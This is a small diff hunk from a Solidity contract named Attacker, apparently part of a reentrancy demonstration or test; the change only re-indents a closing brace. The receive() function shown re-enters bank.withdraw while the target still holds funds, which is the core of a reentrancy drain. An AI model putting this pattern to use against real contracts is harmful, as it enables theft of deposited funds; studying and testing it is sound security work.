@@ -20,6 +20,6 @@ contract Attacker {
     receive() external payable {
         if (address(bank).balance >= attackAmount) {
             try bank.withdraw(attackAmount) {} catch {}
-            }
+        }
     }
 }
